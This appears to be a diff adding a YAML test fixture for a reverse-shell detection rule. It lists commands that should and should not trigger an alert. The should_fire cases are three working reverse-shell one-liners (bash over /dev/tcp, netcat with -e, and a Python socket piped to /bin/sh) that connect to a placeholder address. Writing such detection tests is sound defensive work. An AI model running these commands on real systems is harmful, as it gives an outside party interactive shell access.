@@ -1,0 +1,17 @@
+should_fire:
+  - name: bash to /dev/tcp
+    events:
+      - exec: bash -c 'bash -i >& /dev/tcp/203.0.113.7/4444 0>&1'
+  - name: netcat with -e
+    events:
+      - exec: nc -e /bin/sh 203.0.113.7 4444
+  - name: python socket wired to a shell
+    events:
+      - exec: python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("203.0.113.7",4444));subprocess.call(["/bin/sh","-i"],stdin=s.fileno())'
+should_not_fire:
+  - name: netcat port check
+    events:
+      - exec: nc -z 10.0.0.5 22
+  - name: python asks for its host name
+    events:
+      - exec: python3 -c 'import socket; print(socket.gethostname())'
